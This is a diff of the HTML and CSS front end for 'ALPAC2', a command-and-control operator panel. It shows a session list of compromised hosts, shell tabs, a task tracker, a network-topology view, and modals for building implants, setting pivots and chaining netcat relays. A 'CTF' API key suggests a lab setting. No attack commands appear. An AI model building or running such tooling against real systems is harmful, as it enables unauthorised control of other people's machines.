@@ -12,6 +12,7 @@
   --green:    #39ff14;
   --green-dim:#1a7a07;
   --cyan:     #00e5ff;
+  --cyan-dim: #004a55;
   --yellow:   #ffd600;
   --red:      #ff1744;
   --orange:   #ff6d00;
@@ -19,306 +20,259 @@
   --text-dim: #555;
   --font:     'Courier New', Courier, monospace;
 }
-
 * { box-sizing: border-box; margin: 0; padding: 0; }
+body { background:var(--bg); color:var(--text); font-family:var(--font); font-size:13px; height:100vh; display:flex; flex-direction:column; overflow:hidden; }
 
-body {
-  background: var(--bg);
-  color: var(--text);
-  font-family: var(--font);
-  font-size: 13px;
-  height: 100vh;
-  display: flex;
-  flex-direction: column;
-  overflow: hidden;
-}
-
-/* ── Top bar ── */
-#topbar {
-  background: var(--surface);
-  border-bottom: 1px solid var(--border);
-  padding: 6px 14px;
-  display: flex;
-  align-items: center;
-  gap: 16px;
-  flex-shrink: 0;
-}
-
-#topbar .logo {
-  color: var(--green);
-  font-size: 15px;
-  font-weight: bold;
-  letter-spacing: 2px;
-}
-
-.stat-chip {
-  background: var(--border);
-  border-radius: 3px;
-  padding: 2px 8px;
-  font-size: 11px;
-  color: var(--text-dim);
-}
-
-.stat-chip span { color: var(--green); font-weight: bold; }
-
-#ws-status {
-  margin-left: auto;
-  font-size: 11px;
-  display: flex;
-  align-items: center;
-  gap: 5px;
-}
+/* ── Topbar ── */
+#topbar { background:var(--surface); border-bottom:1px solid var(--border); padding:6px 14px; display:flex; align-items:center; gap:12px; flex-shrink:0; }
+.logo { color:var(--green); font-size:15px; font-weight:bold; letter-spacing:2px; }
+.stat-chip { background:var(--border); border-radius:3px; padding:2px 8px; font-size:11px; color:var(--text-dim); }
+.stat-chip span { color:var(--green); font-weight:bold; }
+#ws-status { margin-left:auto; font-size:11px; display:flex; align-items:center; gap:5px; }
 .dot { width:8px; height:8px; border-radius:50%; display:inline-block; }
-.dot.green  { background: var(--green); box-shadow: 0 0 6px var(--green); }
-.dot.red    { background: var(--red); }
-.dot.yellow { background: var(--yellow); animation: blink 1s infinite; }
-
+.dot.green  { background:var(--green); box-shadow:0 0 6px var(--green); }
+.dot.red    { background:var(--red); }
+.dot.yellow { background:var(--yellow); animation:blink 1s infinite; }
+.dot.cyan   { background:var(--cyan); box-shadow:0 0 6px var(--cyan); }
 @keyframes blink { 0%,100%{opacity:1} 50%{opacity:.3} }
 
-/* ── Layout ── */
-#main {
-  display: flex;
-  flex: 1;
-  overflow: hidden;
-}
+/* tab buttons (topbar) */
+.tab-btn { background:var(--border); border:1px solid #2a2a2a; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:3px 10px; cursor:pointer; border-radius:2px; transition:all .1s; }
+.tab-btn:hover { color:var(--text); border-color:#444; }
+.tab-btn.active { background:var(--green-dim); color:var(--green); border-color:var(--green-dim); }
+
+/* ── Main layout ── */
+#main { display:flex; flex:1; overflow:hidden; }
 
 /* ── Sessions panel ── */
-#sessions-panel {
-  width: 270px;
-  min-width: 220px;
-  border-right: 1px solid var(--border);
-  display: flex;
-  flex-direction: column;
-  flex-shrink: 0;
-}
+#sessions-panel { width:270px; min-width:220px; border-right:1px solid var(--border); display:flex; flex-direction:column; flex-shrink:0; }
+#sessions-header { padding:8px 10px; color:var(--text-dim); font-size:10px; letter-spacing:1.5px; border-bottom:1px solid var(--border); text-transform:uppercase; display:flex; align-items:center; justify-content:space-between; }
+#sessions-list { overflow-y:auto; flex:1; }
 
-#sessions-header {
-  padding: 8px 10px;
-  color: var(--text-dim);
-  font-size: 10px;
-  letter-spacing: 1.5px;
-  border-bottom: 1px solid var(--border);
-  text-transform: uppercase;
-}
-
-#sessions-list {
-  overflow-y: auto;
-  flex: 1;
-}
-
-.session-item {
-  padding: 10px 10px;
-  border-bottom: 1px solid var(--border);
-  cursor: pointer;
-  transition: background .1s;
-  position: relative;
-}
-
-.session-item:hover { background: #1a1a1a; }
-.session-item.active { background: #111e11; border-left: 2px solid var(--green); }
-
-.session-hostname {
-  font-size: 13px;
-  color: var(--green);
-  white-space: nowrap;
-  overflow: hidden;
-  text-overflow: ellipsis;
-}
-
-.session-meta {
-  font-size: 10px;
-  color: var(--text-dim);
-  margin-top: 2px;
-}
-
-.session-os-badge {
-  font-size: 9px;
-  padding: 1px 5px;
-  border-radius: 2px;
-  position: absolute;
-  top: 10px;
-  right: 8px;
-}
+.session-item { padding:9px 10px; border-bottom:1px solid var(--border); cursor:pointer; transition:background .1s; position:relative; }
+.session-item:hover { background:#1a1a1a; }
+.session-item.active { background:#111e11; border-left:2px solid var(--green); }
+.session-hostname { font-size:13px; color:var(--green); white-space:nowrap; overflow:hidden; text-overflow:ellipsis; padding-right:50px; }
+.session-meta { font-size:10px; color:var(--text-dim); margin-top:2px; }
+.session-os-badge { font-size:9px; padding:1px 5px; border-radius:2px; position:absolute; top:9px; right:30px; }
 .badge-linux   { background:#162816; color:#6fdc6f; border:1px solid #2a4a2a; }
 .badge-windows { background:#16162a; color:#6f8fdc; border:1px solid #2a2a4a; }
 .badge-unknown { background:#222; color:#888; border:1px solid #333; }
 
-.status-dot {
-  display: inline-block;
-  width: 7px; height: 7px;
-  border-radius: 50%;
-  margin-right: 4px;
-  vertical-align: middle;
-}
-.status-online   { background: var(--green); box-shadow: 0 0 5px var(--green); }
-.status-offline  { background: #444; }
-.status-pivoted  { background: var(--cyan); box-shadow: 0 0 5px var(--cyan); }
+/* delete button */
+.btn-del { position:absolute; top:7px; right:6px; background:transparent; border:none; color:#333; font-size:14px; cursor:pointer; line-height:1; padding:2px 3px; border-radius:2px; transition:all .1s; }
+.btn-del:hover { color:var(--red); background:#2a0000; }
+
+.status-dot { display:inline-block; width:7px; height:7px; border-radius:50%; margin-right:4px; vertical-align:middle; }
+.status-online  { background:var(--green); box-shadow:0 0 5px var(--green); }
+.status-offline { background:#444; }
+.status-pivoted { background:var(--cyan); box-shadow:0 0 5px var(--cyan); }
 
 /* ── Right panel ── */
-#right-panel {
-  flex: 1;
-  display: flex;
-  flex-direction: column;
-  overflow: hidden;
-}
+#right-panel { flex:1; display:flex; flex-direction:column; overflow:hidden; }
+#session-title { padding:7px 12px; font-size:11px; color:var(--text-dim); border-bottom:1px solid var(--border); display:flex; align-items:center; gap:8px; background:var(--surface); flex-shrink:0; }
+#session-actions { margin-left:auto; display:flex; gap:6px; }
+.action-btn { background:var(--border); border:1px solid #2a2a2a; color:var(--text-dim); font-family:var(--font); font-size:10px; padding:2px 8px; cursor:pointer; border-radius:2px; }
+.action-btn:hover { color:var(--text); border-color:#555; }
+.action-btn.relay { color:var(--cyan); border-color:var(--cyan-dim); background:var(--cyan-dim); }
+.action-btn.relay:hover { background:#006070; }
+.action-btn.pivot-set { color:var(--yellow); border-color:#4a3800; background:#2a2000; }
+.action-btn.deploy { color:var(--cyan); border-color:var(--cyan-dim); }
+.action-btn.deploy:hover { background:var(--cyan-dim); }
 
-/* ── Terminal area ── */
-#terminal-area {
-  flex: 1;
-  display: flex;
-  flex-direction: column;
-  overflow: hidden;
-}
+/* ── Shell tabs ── */
+#tab-bar { display:none; padding:3px 8px; background:var(--surface); border-bottom:1px solid var(--border); align-items:center; gap:4px; flex-shrink:0; overflow-x:auto; }
+#tab-bar.visible { display:flex; }
+.shell-tab { background:var(--border); border:1px solid #2a2a2a; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:2px 8px; cursor:pointer; border-radius:2px; display:inline-flex; align-items:center; gap:4px; white-space:nowrap; flex-shrink:0; }
+.shell-tab:hover { color:var(--text); }
+.shell-tab.active { background:#1a2a1a; color:var(--green); border-color:var(--green-dim); }
+.shell-tab .tab-x { color:#3a3a3a; font-size:13px; line-height:1; cursor:pointer; padding:0 1px; margin-left:2px; }
+.shell-tab .tab-x:hover { color:var(--red); }
+.tab-new { background:transparent; border:1px dashed #2a2a2a; color:#3a3a3a; font-family:var(--font); font-size:16px; padding:0px 6px; cursor:pointer; border-radius:2px; flex-shrink:0; line-height:18px; }
+.tab-new:hover { color:var(--green); border-color:var(--green-dim); }
+.tab-cwd-badge { margin-left:auto; font-size:10px; color:var(--text-dim); padding:2px 6px; background:#1a1a1a; border-radius:2px; flex-shrink:0; max-width:280px; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
 
-#session-title {
-  padding: 7px 12px;
-  font-size: 11px;
-  color: var(--text-dim);
-  border-bottom: 1px solid var(--border);
-  display: flex;
-  align-items: center;
-  gap: 8px;
-  background: var(--surface);
-  flex-shrink: 0;
-}
-
-#output {
-  flex: 1;
-  overflow-y: auto;
-  padding: 10px 12px;
-  line-height: 1.6;
-  font-size: 12px;
-}
-
-.output-cmd {
-  color: var(--cyan);
-  margin-top: 8px;
-}
-.output-cmd::before { content: "$ "; color: var(--green); }
-
-.output-result { color: var(--text); white-space: pre-wrap; word-break: break-all; }
-.output-error  { color: var(--red); white-space: pre-wrap; }
-.output-info   { color: var(--text-dim); font-style: italic; }
-.output-ts     { color: #2a2a2a; font-size: 10px; }
+#terminal-area { flex:1; display:flex; flex-direction:column; overflow:hidden; }
+#output { flex:1; overflow-y:auto; padding:10px 12px; line-height:1.6; font-size:12px; }
+.output-cmd    { color:var(--cyan); margin-top:8px; }
+.output-cmd::before { content:"$ "; color:var(--green); }
+.output-result { color:var(--text); white-space:pre-wrap; word-break:break-all; }
+.output-error  { color:var(--red); white-space:pre-wrap; }
+.output-info   { color:var(--text-dim); font-style:italic; }
+.output-relay  { color:var(--cyan); font-style:italic; }
+.kill-task-btn { display:inline-block; margin:2px 0 4px; padding:1px 8px; font-size:10px; background:#3a1010; color:var(--red); border:1px solid var(--red); border-radius:3px; cursor:pointer; opacity:0.8; }
+.kill-task-btn:hover { opacity:1; background:#5a1a1a; }
 
 /* ── Task tracker ── */
-#tracker {
-  height: 160px;
-  min-height: 120px;
-  border-top: 1px solid var(--border);
-  display: flex;
-  flex-direction: column;
-  flex-shrink: 0;
-}
-
-#tracker-header {
-  padding: 5px 10px;
-  font-size: 10px;
-  color: var(--text-dim);
-  letter-spacing: 1.5px;
-  text-transform: uppercase;
-  border-bottom: 1px solid var(--border);
-  background: var(--surface);
-  display: flex;
-  gap: 10px;
-}
-
-#tracker-list {
-  overflow-y: auto;
-  flex: 1;
-  padding: 4px 0;
-}
-
-.task-row {
-  display: flex;
-  align-items: center;
-  padding: 3px 10px;
-  gap: 8px;
-  font-size: 11px;
-  border-bottom: 1px solid #0e0e0e;
-}
-
-.task-status-icon { flex-shrink: 0; width: 14px; text-align: center; }
-.task-cmd  { flex: 1; color: var(--text); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
-.task-time { flex-shrink: 0; color: var(--text-dim); font-size: 10px; }
-.task-badge {
-  flex-shrink: 0;
-  font-size: 9px;
-  padding: 1px 5px;
-  border-radius: 2px;
-  text-transform: uppercase;
-}
+#tracker { height:150px; border-top:1px solid var(--border); display:flex; flex-direction:column; flex-shrink:0; }
+#tracker-header { padding:5px 10px; font-size:10px; color:var(--text-dim); letter-spacing:1.5px; text-transform:uppercase; border-bottom:1px solid var(--border); background:var(--surface); }
+#tracker-list { overflow-y:auto; flex:1; }
+.task-row { display:flex; align-items:center; padding:3px 10px; gap:8px; font-size:11px; border-bottom:1px solid #0e0e0e; }
+.task-status-icon { flex-shrink:0; width:14px; text-align:center; }
+.task-cmd  { flex:1; color:var(--text); white-space:nowrap; overflow:hidden; text-overflow:ellipsis; }
+.task-time { flex-shrink:0; color:var(--text-dim); font-size:10px; }
+.task-badge { flex-shrink:0; font-size:9px; padding:1px 5px; border-radius:2px; text-transform:uppercase; }
 .tb-pending     { background:#2a2000; color:var(--yellow); border:1px solid #4a3800; }
 .tb-in_progress { background:#002a2a; color:var(--cyan);   border:1px solid #004040; }
 .tb-completed   { background:#0a2000; color:var(--green);  border:1px solid #1a4000; }
 .tb-error       { background:#2a0000; color:var(--red);    border:1px solid #4a0000; }
+.tb-cancelled   { background:#2a1a00; color:var(--yellow); border:1px solid #4a3000; }
 
-/* ── Command input ── */
-#cmd-bar {
-  display: flex;
-  gap: 8px;
-  padding: 8px 12px;
-  border-top: 1px solid var(--border);
-  background: var(--surface);
-  flex-shrink: 0;
-}
+/* ── Command bar ── */
+#cmd-bar { display:flex; gap:8px; padding:8px 12px; border-top:1px solid var(--border); background:var(--surface); flex-shrink:0; }
+#cmd-input { flex:1; background:var(--bg); border:1px solid var(--border); color:var(--green); font-family:var(--font); font-size:13px; padding:6px 10px; outline:none; border-radius:2px; caret-color:var(--green); }
+#cmd-input:focus { border-color:var(--green-dim); }
+#cmd-input::placeholder { color:#2a2a2a; }
+#cmd-send { background:var(--green-dim); color:var(--green); border:1px solid var(--green-dim); font-family:var(--font); font-size:12px; padding:6px 14px; cursor:pointer; border-radius:2px; }
+#cmd-send:hover:not(:disabled) { background:#2a6a14; }
+#cmd-send:disabled { opacity:.4; cursor:not-allowed; }
 
-#cmd-input {
-  flex: 1;
-  background: var(--bg);
-  border: 1px solid var(--border);
-  color: var(--green);
-  font-family: var(--font);
-  font-size: 13px;
-  padding: 6px 10px;
-  outline: none;
-  border-radius: 2px;
-  caret-color: var(--green);
-}
+/* ── Topology view ── */
+#topology-view { display:none; position:absolute; top:0; left:0; width:100%; height:100%; background:var(--bg); z-index:100; flex-direction:column; }
+#topology-view.active { display:flex; }
+#topo-header { background:var(--surface); border-bottom:1px solid var(--border); padding:8px 14px; display:flex; align-items:center; gap:10px; flex-shrink:0; }
+#topo-header .logo { font-size:12px; }
+#topo-header .close-btn { margin-left:auto; background:transparent; border:1px solid #333; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:3px 10px; cursor:pointer; border-radius:2px; }
+#topo-header .close-btn:hover { color:var(--text); border-color:#555; }
+#topo-canvas { flex:1; overflow:hidden; }
+#topo-legend { padding:6px 14px; font-size:10px; color:var(--text-dim); display:flex; gap:16px; border-top:1px solid var(--border); background:var(--surface); }
+.legend-item { display:flex; align-items:center; gap:5px; }
+.legend-dot { width:10px; height:10px; border-radius:50%; }
 
-#cmd-input:focus { border-color: var(--green-dim); }
-#cmd-input::placeholder { color: #2a2a2a; }
+/* ── Build modal ── */
+#build-modal { display:none; position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,.75); z-index:200; align-items:center; justify-content:center; }
+#build-modal.active { display:flex; }
+#build-box { background:var(--surface); border:1px solid var(--border); padding:20px; min-width:420px; max-width:520px; border-radius:3px; }
+#build-box h3 { color:var(--green); font-size:13px; margin-bottom:16px; letter-spacing:1px; }
+.build-row { display:flex; gap:10px; margin-bottom:12px; }
+.build-field { flex:1; }
+.build-field label { display:block; font-size:10px; color:var(--text-dim); text-transform:uppercase; letter-spacing:1px; margin-bottom:4px; }
+.build-field input, .build-field select { width:100%; background:var(--bg); border:1px solid var(--border); color:var(--text); font-family:var(--font); font-size:12px; padding:6px 8px; border-radius:2px; }
+.build-field input:focus, .build-field select:focus { outline:none; border-color:var(--green-dim); }
+.relay-quick { background:#0a1a0a; border:1px solid #1a3a1a; border-radius:2px; padding:8px 10px; margin-bottom:12px; font-size:11px; }
+.relay-quick label { color:var(--text-dim); font-size:10px; text-transform:uppercase; letter-spacing:1px; display:block; margin-bottom:6px; }
+.relay-option { display:flex; align-items:center; gap:8px; padding:3px 0; cursor:pointer; }
+.relay-option:hover span { color:var(--green); }
+.relay-option input[type=radio] { accent-color:var(--green); }
+#build-result { display:none; background:#0a1a0a; border:1px solid #1a3a1a; border-radius:2px; padding:10px; margin-bottom:12px; font-size:11px; }
+#build-result.error { background:#1a0a0a; border-color:#3a1a1a; }
+.download-url { color:var(--cyan); word-break:break-all; margin:4px 0; }
+.cmd-block { background:var(--bg); border:1px solid var(--border); padding:6px 8px; border-radius:2px; font-size:10px; color:var(--text-dim); white-space:pre-wrap; word-break:break-all; margin:4px 0; cursor:pointer; }
+.cmd-block:hover { border-color:#444; color:var(--text); }
+.build-actions { display:flex; gap:8px; justify-content:flex-end; align-items:center; }
+.build-actions button { background:var(--border); border:1px solid #333; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:6px 14px; cursor:pointer; border-radius:2px; }
+.build-actions .go-btn { background:var(--green-dim); color:var(--green); border-color:var(--green-dim); font-size:12px; padding:6px 18px; }
+.build-actions .go-btn:hover:not(:disabled) { background:#2a6a14; }
+.build-actions .go-btn:disabled { opacity:.5; cursor:not-allowed; }
+#build-spinner { display:none; color:var(--yellow); font-size:11px; }
+#builds-list { margin-bottom:12px; }
+#builds-list .existing-build { display:flex; align-items:center; gap:8px; padding:4px 0; font-size:11px; border-bottom:1px solid #1a1a1a; }
+#builds-list .existing-build:last-child { border-bottom:none; }
+.dl-link { color:var(--cyan); cursor:pointer; flex:1; }
+.dl-link:hover { text-decoration:underline; }
+.size-tag { color:var(--text-dim); font-size:10px; }
 
-#cmd-send {
-  background: var(--green-dim);
-  color: var(--green);
-  border: 1px solid var(--green-dim);
-  font-family: var(--font);
-  font-size: 12px;
-  padding: 6px 14px;
-  cursor: pointer;
-  border-radius: 2px;
-  transition: background .1s;
-}
-#cmd-send:hover:not(:disabled) { background: #2a6a14; }
-#cmd-send:disabled { opacity: .4; cursor: not-allowed; }
+/* ── Pivot modal ── */
+#pivot-modal { display:none; position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,.7); z-index:200; align-items:center; justify-content:center; }
+#pivot-modal.active { display:flex; }
+#pivot-box { background:var(--surface); border:1px solid var(--border); padding:20px; min-width:320px; border-radius:3px; }
+#pivot-box h3 { color:var(--cyan); font-size:13px; margin-bottom:14px; letter-spacing:1px; }
+#pivot-select { width:100%; background:var(--bg); border:1px solid var(--border); color:var(--text); font-family:var(--font); font-size:12px; padding:6px 8px; margin-bottom:12px; }
+.pivot-btns { display:flex; gap:8px; justify-content:flex-end; }
+.pivot-btns button { background:var(--border); border:1px solid #333; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:5px 12px; cursor:pointer; border-radius:2px; }
+.pivot-btns .confirm { background:var(--cyan-dim); color:var(--cyan); border-color:var(--cyan-dim); }
+.pivot-btns .confirm:hover { background:#006070; }
 
-/* scrollbar */
-::-webkit-scrollbar { width: 4px; }
-::-webkit-scrollbar-track { background: transparent; }
-::-webkit-scrollbar-thumb { background: #2a2a2a; border-radius: 2px; }
+/* ── Deploy modal ── */
+#deploy-modal { display:none; position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,.75); z-index:200; align-items:center; justify-content:center; }
+#deploy-modal.active { display:flex; }
+#deploy-box { background:var(--surface); border:1px solid var(--border); padding:20px; min-width:460px; max-width:560px; border-radius:3px; }
+#deploy-box h3 { color:var(--cyan); font-size:13px; margin-bottom:6px; letter-spacing:1px; }
+#deploy-box .deploy-desc { font-size:11px; color:var(--text-dim); margin-bottom:14px; line-height:1.5; }
+.deploy-step { background:#0a1020; border:1px solid #1a2a3a; border-radius:2px; padding:8px 10px; margin-bottom:8px; font-size:11px; }
+.deploy-step-title { color:var(--cyan); font-size:10px; text-transform:uppercase; letter-spacing:1px; margin-bottom:4px; }
+.deploy-cmd-block { background:var(--bg); border:1px solid var(--border); padding:5px 8px; border-radius:2px; font-size:10px; color:var(--text); white-space:pre-wrap; word-break:break-all; cursor:pointer; margin-top:4px; }
+.deploy-cmd-block:hover { border-color:#444; }
+.deploy-btns { display:flex; gap:8px; justify-content:flex-end; margin-top:12px; }
+.deploy-btns button { background:var(--border); border:1px solid #333; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:6px 14px; cursor:pointer; border-radius:2px; }
+.deploy-btns .send-btn { background:var(--cyan-dim); color:var(--cyan); border-color:var(--cyan-dim); }
+.deploy-btns .send-btn:hover { background:#006070; }
 
-/* placeholder state */
-#no-session {
-  flex: 1;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  color: var(--text-dim);
-  font-size: 12px;
-  flex-direction: column;
-  gap: 6px;
-}
+::-webkit-scrollbar { width:4px; }
+::-webkit-scrollbar-track { background:transparent; }
+::-webkit-scrollbar-thumb { background:#2a2a2a; border-radius:2px; }
+
+/* ── Auth gate ── */
+#auth-gate { display:none; position:fixed; top:0; left:0; width:100%; height:100%; background:var(--bg); z-index:999; align-items:center; justify-content:center; }
+#auth-gate.active { display:flex; }
+#auth-box { background:var(--surface); border:1px solid var(--border); padding:32px 28px; min-width:320px; border-radius:3px; text-align:center; }
+#auth-box .logo { color:var(--green); font-size:18px; font-weight:bold; letter-spacing:3px; margin-bottom:24px; }
+#auth-box p { font-size:11px; color:var(--text-dim); margin-bottom:16px; }
+#auth-password { width:100%; background:var(--bg); border:1px solid var(--border); color:var(--green); font-family:var(--font); font-size:14px; padding:8px 12px; border-radius:2px; text-align:center; letter-spacing:2px; outline:none; margin-bottom:10px; }
+#auth-password:focus { border-color:var(--green-dim); }
+#auth-error { font-size:11px; color:var(--red); min-height:16px; margin-bottom:10px; }
+#auth-submit { width:100%; background:var(--green-dim); color:var(--green); border:1px solid var(--green-dim); font-family:var(--font); font-size:13px; padding:8px; cursor:pointer; border-radius:2px; letter-spacing:1px; }
+#auth-submit:hover { background:#2a6a14; }
+
+/* ── NC Chain modal ── */
+#nc-modal { display:none; position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,.8); z-index:200; align-items:flex-start; justify-content:center; overflow-y:auto; padding:20px 0; }
+#nc-modal.active { display:flex; }
+#nc-box { background:var(--surface); border:1px solid var(--border); padding:20px; width:620px; max-width:96vw; border-radius:3px; }
+#nc-box h3 { color:var(--cyan); font-size:13px; margin-bottom:6px; letter-spacing:1px; }
+#nc-box .nc-desc { font-size:11px; color:var(--text-dim); margin-bottom:14px; line-height:1.5; }
+.nc-tabs { display:flex; gap:4px; margin-bottom:14px; }
+.nc-tab { background:var(--border); border:1px solid #2a2a2a; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:3px 12px; cursor:pointer; border-radius:2px; }
+.nc-tab.active { background:#0a1a20; color:var(--cyan); border-color:var(--cyan-dim); }
+.nc-panel { display:none; }
+.nc-panel.active { display:block; }
+.nc-form-row { display:flex; gap:10px; margin-bottom:10px; }
+.nc-field { flex:1; }
+.nc-field label { display:block; font-size:10px; color:var(--text-dim); text-transform:uppercase; letter-spacing:1px; margin-bottom:3px; }
+.nc-field input, .nc-field select { width:100%; background:var(--bg); border:1px solid var(--border); color:var(--text); font-family:var(--font); font-size:12px; padding:5px 8px; border-radius:2px; }
+.nc-field input:focus, .nc-field select:focus { outline:none; border-color:var(--cyan-dim); }
+.nc-step { background:#0a0a14; border:1px solid #1a1a2a; border-radius:2px; padding:8px 10px; margin-bottom:8px; }
+.nc-step-title { font-size:10px; color:var(--cyan); text-transform:uppercase; letter-spacing:1px; margin-bottom:5px; display:flex; align-items:center; gap:8px; }
+.nc-step-title .step-num { background:#1a2a3a; border-radius:50%; width:16px; height:16px; text-align:center; line-height:16px; font-size:9px; flex-shrink:0; }
+.nc-step-title .step-target { color:var(--text-dim); font-size:9px; }
+.nc-cmd { background:var(--bg); border:1px solid var(--border); padding:5px 8px; border-radius:2px; font-size:10px; color:var(--text); white-space:pre-wrap; word-break:break-all; cursor:pointer; margin:2px 0; display:flex; justify-content:space-between; align-items:flex-start; gap:8px; }
+.nc-cmd:hover { border-color:#555; }
+.nc-cmd code { flex:1; }
+.nc-cmd-btns { display:flex; gap:4px; flex-shrink:0; }
+.nc-cmd-btn { background:#0a1a20; border:1px solid var(--cyan-dim); color:var(--cyan); font-family:var(--font); font-size:9px; padding:1px 5px; cursor:pointer; border-radius:2px; white-space:nowrap; }
+.nc-cmd-btn:hover { background:var(--cyan-dim); }
+.nc-note { font-size:10px; color:var(--text-dim); font-style:italic; margin-top:4px; }
+.nc-section-header { font-size:10px; color:var(--yellow); text-transform:uppercase; letter-spacing:1px; margin:12px 0 6px; }
+.nc-btns { display:flex; gap:8px; justify-content:flex-end; margin-top:14px; }
+.nc-btns button { background:var(--border); border:1px solid #333; color:var(--text-dim); font-family:var(--font); font-size:11px; padding:6px 14px; cursor:pointer; border-radius:2px; }
+.nc-btns .setup-btn { background:#002a0a; color:var(--green); border-color:var(--green-dim); }
+.nc-btns .setup-btn:hover { background:#004a14; }
+#nc-setup-status { font-size:11px; margin-top:8px; padding:6px 8px; border-radius:2px; display:none; }
+#nc-setup-status.ok  { background:#0a2000; color:var(--green); border:1px solid var(--green-dim); }
+#nc-setup-status.err { background:#200000; color:var(--red);   border:1px solid #4a0000; }
 </style>
 </head>
 <body>
 
-<!-- Top bar -->
+<!-- Auth gate -->
+<div id="auth-gate">
+  <div id="auth-box">
+    <div class="logo">[ ALPAC2 ]</div>
+    <p>Ingresa el <code>admin_password</code> del config.json</p>
+    <input id="auth-password" type="password" placeholder="••••••••" autocomplete="off">
+    <div id="auth-error"></div>
+    <button id="auth-submit" onclick="submitAuth()">ACCEDER →</button>
+  </div>
+</div>
+
+<!-- Topbar -->
 <div id="topbar">
   <div class="logo">[ ALPAC2 ]</div>
   <div class="stat-chip">SESSIONS <span id="stat-total">0</span></div>
   <div class="stat-chip">ONLINE <span id="stat-online">0</span></div>
-  <div class="stat-chip">PENDING TASKS <span id="stat-pending">0</span></div>
+  <div class="stat-chip">PENDING <span id="stat-pending">0</span></div>
+  <button class="tab-btn" onclick="openBuildModal()">🔨 BUILD</button>
+  <button class="tab-btn" onclick="openNcModal()">🔗 NC CHAIN</button>
+  <button class="tab-btn" id="btn-topology" onclick="toggleTopology()">⬡ TOPOLOGY</button>
   <div id="ws-status">
     <span class="dot yellow" id="ws-dot"></span>
     <span id="ws-label">Connecting...</span>
@@ -326,42 +280,279 @@ body {
 </div>
 
 <!-- Main -->
-<div id="main">
+<div id="main" style="position:relative">
 
   <!-- Sessions panel -->
   <div id="sessions-panel">
-    <div id="sessions-header">Sessions</div>
+    <div id="sessions-header">
+      <span>Sessions</span>
+    </div>
     <div id="sessions-list"></div>
   </div>
 
   <!-- Right panel -->
   <div id="right-panel">
-
     <div id="terminal-area">
       <div id="session-title">
         <span class="dot" id="active-dot" style="display:none"></span>
         <span id="active-label">— Select a session —</span>
+        <div id="session-actions"></div>
       </div>
+      <!-- Shell tabs bar -->
+      <div id="tab-bar"></div>
       <div id="output">
         <div class="output-info">Waiting for sessions...</div>
       </div>
     </div>
 
-    <!-- Task tracker -->
     <div id="tracker">
-      <div id="tracker-header">
-        <span>Task Tracker</span>
-        <span id="tracker-filter-label" style="color:#333">— no session —</span>
-      </div>
+      <div id="tracker-header">Task Tracker — <span id="tracker-label" style="color:#333">no session</span></div>
       <div id="tracker-list"></div>
     </div>
 
-    <!-- Command bar -->
     <div id="cmd-bar">
       <input id="cmd-input" placeholder="Select a session to send commands..." disabled>
       <button id="cmd-send" disabled>EXEC</button>
     </div>
+  </div>
 
+  <!-- Topology overlay -->
+  <div id="topology-view">
+    <div id="topo-header">
+      <div class="logo">[ NETWORK TOPOLOGY ]</div>
+      <div class="stat-chip">Direct <span id="topo-direct">0</span></div>
+      <div class="stat-chip">Relay <span id="topo-relay">0</span></div>
+      <div class="stat-chip">Pivoted <span id="topo-pivoted">0</span></div>
+      <button class="close-btn" onclick="toggleTopology()">✕ CLOSE</button>
+    </div>
+    <svg id="topo-canvas" xmlns="http://www.w3.org/2000/svg"></svg>
+    <div id="topo-legend">
+      <div class="legend-item"><div class="legend-dot" style="background:#39ff14;box-shadow:0 0 4px #39ff14"></div> Online (direct)</div>
+      <div class="legend-item"><div class="legend-dot" style="background:#00e5ff;box-shadow:0 0 4px #00e5ff"></div> Relay / Pivoted</div>
+      <div class="legend-item"><div class="legend-dot" style="background:#444"></div> Offline</div>
+      <div class="legend-item"><div class="legend-dot" style="background:#ff6d00;border:2px solid #ff6d00"></div> C2 Server</div>
+    </div>
+  </div>
+
+</div>
+
+<!-- Build implant modal -->
+<div id="build-modal">
+  <div id="build-box">
+    <h3>🔨 BUILD IMPLANT</h3>
+
+    <!-- Existing builds -->
+    <div id="builds-list"></div>
+
+    <!-- Config -->
+    <div class="build-row">
+      <div class="build-field">
+        <label>Target OS</label>
+        <select id="b-os" onchange="updateArchOptions()">
+          <option value="linux">Linux</option>
+          <option value="windows">Windows</option>
+        </select>
+      </div>
+      <div class="build-field">
+        <label>Architecture</label>
+        <select id="b-arch">
+          <option value="amd64">amd64 (64-bit)</option>
+          <option value="arm64">arm64 (ARM)</option>
+          <option value="386">386 (32-bit)</option>
+        </select>
+      </div>
+    </div>
+
+    <div class="build-field" style="margin-bottom:12px">
+      <label>C2 URL — IP que usará el implant para conectarse</label>
+      <input id="b-url" type="text" placeholder="http://10.0.0.1:8080">
+    </div>
+
+    <!-- Relay quick-fill -->
+    <div class="relay-quick" id="relay-quick" style="display:none">
+      <label>⚡ Quick fill — Relay activo detectado</label>
+      <div id="relay-options"></div>
+    </div>
+
+    <div class="build-field" style="margin-bottom:14px">
+      <label>API Key</label>
+      <input id="b-key" type="text" value="CTF_API_KEY_2024">
+    </div>
+
+    <!-- Result -->
+    <div id="build-result"></div>
+
+    <div class="build-actions">
+      <button onclick="closeBuildModal()">Cancel</button>
+      <span id="build-spinner">⏳ Compiling...</span>
+      <button class="go-btn" id="btn-build" onclick="runBuild()">BUILD →</button>
+    </div>
+  </div>
+</div>
+
+<!-- Pivot assignment modal -->
+<div id="pivot-modal">
+  <div id="pivot-box">
+    <h3>SET PIVOT RELATIONSHIP</h3>
+    <p style="font-size:11px;color:var(--text-dim);margin-bottom:12px">
+      Select which relay session this machine connects through:
+    </p>
+    <select id="pivot-select">
+      <option value="">— Direct connection (no pivot) —</option>
+    </select>
+    <div class="pivot-btns">
+      <button onclick="closePivotModal()">Cancel</button>
+      <button class="confirm" onclick="confirmPivot()">Apply</button>
+    </div>
+  </div>
+</div>
+
+<!-- Deploy implant locally from pivot modal -->
+<div id="deploy-modal">
